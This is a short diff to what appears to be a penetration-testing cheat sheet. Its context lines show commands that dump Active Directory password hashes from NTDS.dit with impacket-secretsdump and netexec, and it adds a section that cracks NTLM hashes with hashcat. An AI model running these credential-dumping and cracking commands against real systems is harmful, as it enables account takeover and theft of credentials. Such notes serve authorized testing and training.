@@ -90,3 +90,13 @@ impacket-secretsdump -ntds NTDS.dit -system SYSTEM LOCAL
 netexec smb <TARGET IP> -u <USERNAME> -p <PASSWORD> -M ntdsutil
 ```
 
+
+--- 
+
+## Cracking Hashes
+
+#### Using `hashcat`
+```bash
+sudo hashcat -m 1000 <HASH OR HASH FILE> <WORDLIST>
+```
+
